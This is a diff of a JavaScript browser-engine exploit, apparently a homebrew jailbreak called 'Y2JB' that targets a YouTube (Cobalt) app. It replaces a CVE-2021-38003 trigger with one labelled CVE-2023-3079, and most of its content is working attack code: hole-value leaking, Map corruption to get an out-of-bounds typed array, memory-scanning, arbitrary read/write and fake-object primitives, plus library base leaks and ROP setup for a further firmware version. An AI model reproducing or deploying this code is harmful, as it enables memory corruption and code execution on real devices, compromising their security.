@@ -5,7 +5,7 @@
     of the MIT license.  See the LICENSE file for details.
 */
 
-const version_string = "Y2JB 1.7 by Gezine";
+const version_string = "Y2JB 1.8 by Gezine";
 
 function load_localscript(src) {
     return new Promise((resolve, reject) => {
@@ -129,23 +129,22 @@ function toHex(num) {
     return '0x' + BigInt(num).toString(16).padStart(16, '0');
 }
 
+function set_keyed_prop(obj, key, val) {
+    obj[key] = val;
+}
+
 function trigger() {
-    let v1;
-    function f0(v4) {
-        v4(() => { }, v5 => {
-            v1 = v5.errors;
-        });
+    'use strict';
+    const store_mode = [];
+
+    for (let i = 0; i < 0x10000; i++) {
+        set_keyed_prop(arguments, "foo", 1);
     }
-    f0.resolve = function (v6) {
-        return v6;
-    };
-    let v3 = {
-        then(v7, v8) {
-            v8();
-        }
-    };
-    Promise.any.call(f0, [v3]);
-    return v1[1];
+
+    set_keyed_prop(store_mode, 0, 1);
+    set_keyed_prop(arguments, arguments.length, 1);
+
+    return arguments[arguments.length + 1];
 }
 
 (async function() {
@@ -154,16 +153,19 @@ function trigger() {
         await log('Starting Exploit');
         
         await gc();
-        await gc();
-        await gc();
-        await gc();
         
-        // CVE-2021-38003
-        // CVE-2022-4174 faster hole leak
-        // https://starlabs.sg/blog/2022/12-the-hole-new-world-how-a-small-leak-will-sink-a-great-browser-cve-2021-38003/
+        // CVE-2023-3079
+        // https://blog.theori.io/chaining-n-days-to-compromise-all-part-1-chrome-renderer-rce-1afccf56721b
         let hole = trigger();
-        
-        for (let i = 0; i < 0x10; i++) {
+        const VICTIM_MARKERS = [
+            0x5252525111111111n, 0x5252525222222222n,
+            0x5252525333333333n, 0x5252525444444444n
+        ];
+        let sentinel_obj = null;
+        let probe_obj = null;
+        let corrupted = false;
+
+        for (let attempt = 0; attempt < 0x10 && !corrupted; attempt++) {
             map1 = new Map();
             map1.set(1, 1);
             map1.set(hole, 1);
@@ -171,44 +173,99 @@ function trigger() {
             map1.delete(hole);
             map1.delete(1);
             oob_arr = new BigUint64Array([0x4141414141414141n]);
-        }
-        
-        victim_arr = new BigUint64Array([0x4343434343434343n, 0x4343434343434343n]);
-        obj_arr = [{}, {}];
 
-        map1.set(0x1e, -1);
-        gc();
-        map1.set(0x0, 0x1);
-        
-        //oob_arr[31] : 0x2 -- victim_arr length
-        //oob_arr[32] : 0xf -- victim_arr ExternalPointer_t 
-        //oob_arr[33] : 0x27e8412d1 -- victm_arr base_pointer
-        
+            if (map1.size !== -1) {
+                continue;
+            }
+
+            victim_arr = new BigUint64Array(VICTIM_MARKERS);
+            sentinel_obj = {};
+            probe_obj = {};
+            obj_arr = [sentinel_obj, sentinel_obj, sentinel_obj, sentinel_obj];
+
+            map1.set(0x1e, -1);
+            if (map1.size !== 0) {
+                continue;
+            }
+
+            gc();
+            map1.set(0x0, 0x1);
+            corrupted = oob_arr.length > 1;
+        }
+
+        if (!corrupted) {
+            throw new Error("Failed to corrupt oob_arr length");
+        }
+
         await log ("oob_arr length : " + toHex(oob_arr.length));
-        
-        const oob_arr_before = [];
-        for (let i = 0; i < 100; i++) {
+
+        const scan_length = Math.min(oob_arr.length, 0x200);
+        const oob_arr_before = new Array(scan_length);
+        for (let i = 0; i < scan_length; i++) {
             oob_arr_before[i] = oob_arr[i];
         }
-        
-        obj_arr[0] = 0x1n;
 
+        obj_arr[0] = probe_obj;
         let obj_arr_offset = -1;
-        for (let i = 0; i < 100; i++) {
+        for (let i = 0; i < scan_length; i++) {
             if (oob_arr[i] !== oob_arr_before[i]) {
                 obj_arr_offset = i;
                 break;
             }
         }
+        obj_arr[0] = sentinel_obj;
 
-        //await log('obj_arr_offset : ' + obj_arr_offset);
-        
         if (obj_arr_offset === -1) {
-            throw new Error("Failed to get unstable primitive");
+            throw new Error("Failed to locate obj_arr elements. Try again.");
         }
-        
+
+        let victim_data_offset = -1;
+        for (let i = 0; i + 3 < scan_length; i++) {
+            if (oob_arr[i] === VICTIM_MARKERS[0] &&
+                oob_arr[i + 1] === VICTIM_MARKERS[1] &&
+                oob_arr[i + 2] === VICTIM_MARKERS[2] &&
+                oob_arr[i + 3] === VICTIM_MARKERS[3]) {
+                victim_data_offset = i;
+                break;
+            }
+        }
+
+        if (victim_data_offset === -1) {
+            throw new Error("Failed to locate victim_arr data. Try again.");
+        }
+
+        let victim_ext_offset = -1;
+        let victim_base_offset = -1;
+        for (let i = 8; i < scan_length; i++) {
+            if (oob_arr[i - 4] !== 0n ||       // byte_offset
+                oob_arr[i - 3] !== 0x20n ||    // byte_length
+                oob_arr[i - 2] !== 4n ||       // length
+                oob_arr[i - 1] !== 0xfn ||     // on-heap external_pointer
+                (oob_arr[i] & 1n) !== 1n ||
+                oob_arr[i] !== oob_arr[i - 6]) {  // base_pointer == elements
+                continue;
+            }
+            victim_ext_offset = i - 1;
+            victim_base_offset = i;
+            break;
+        }
+
+        if (victim_base_offset === -1) {
+            throw new Error("Failed to locate victim_arr header. Try again.");
+        }
+
+        const victim_data_addr = oob_arr[victim_base_offset] + oob_arr[victim_ext_offset];
+        if (read64_unstable(victim_data_addr) !== VICTIM_MARKERS[0] ||
+            read64_unstable(victim_data_addr + 8n) !== VICTIM_MARKERS[1]) {
+            throw new Error("Unstable read validation failed. Try again.");
+        }
+        write64_unstable(victim_data_addr, VICTIM_MARKERS[0]);
+        if (victim_arr[0] !== VICTIM_MARKERS[0]) {
+            throw new Error("Unstable write validation failed. Try again.");
+        }
+
         await log("Unstable primitive achieved");
-        
+
         function addrof_unstable(obj) {
             const obj_arr_org_value = oob_arr[obj_arr_offset];
             obj_arr[0] = obj;
@@ -216,29 +273,35 @@ function trigger() {
             oob_arr[obj_arr_offset] = obj_arr_org_value;
             return addr;
         }
-        
+
         function read64_unstable(addr) {
-            const victim_arr_org_base = oob_arr[33];
-            oob_arr[33] = addr - 0xfn;
+            const victim_arr_org_ext = oob_arr[victim_ext_offset];
+            const victim_arr_org_base = oob_arr[victim_base_offset];
+            oob_arr[victim_ext_offset] = 0n;
+            oob_arr[victim_base_offset] = addr;
             const value = victim_arr[0];
-            oob_arr[33] = victim_arr_org_base;
+            oob_arr[victim_base_offset] = victim_arr_org_base;
+            oob_arr[victim_ext_offset] = victim_arr_org_ext;
             return value;
         }
-        
+
         function write64_unstable(addr, value) {
-            const victim_arr_org_base = oob_arr[33];
-            oob_arr[33] = addr - 0xfn;
+            const victim_arr_org_ext = oob_arr[victim_ext_offset];
+            const victim_arr_org_base = oob_arr[victim_base_offset];
+            oob_arr[victim_ext_offset] = 0n;
+            oob_arr[victim_base_offset] = addr;
             victim_arr[0] = value;
-            oob_arr[33] = victim_arr_org_base;
+            oob_arr[victim_base_offset] = victim_arr_org_base;
+            oob_arr[victim_ext_offset] = victim_arr_org_ext;
         }
-        
+
         function create_fakeobj_unstable(addr) {
             const obj_arr_org_value = oob_arr[obj_arr_offset];
             oob_arr[obj_arr_offset] = addr + 1n;
             const fake_obj = obj_arr[0];
             oob_arr[obj_arr_offset] = obj_arr_org_value;
             return fake_obj;
-        }                
+        }
         
         // Allocate Large Object Space with proper page metadata
         // Create object array first to initialize page structures
@@ -755,6 +818,21 @@ function trigger() {
             libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
             await log("libstarboard_base @ " + toHex(libstarboard_base));
             
+            libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
+            await log("libc_base @ " + toHex(libc_base));
+
+        } else if (cbn === "07090907") {
+            Y2_VERSION = "01.009.371 (min fw 13.60)";
+            await log("Youtube " + Y2_VERSION + " detected");
+            Y2_OFFSET = Y2_OFFSET_1360;
+            ROP = ROP_1360;
+
+            libcobalt_base = read64(stack_addr + 0x8n) - Y2_OFFSET.LIBCOBALT_LEAK;
+            await log("libcobalt_base @ " + toHex(libcobalt_base));
+
+            libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
+            await log("libstarboard_base @ " + toHex(libstarboard_base));
+
             libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
         } else {
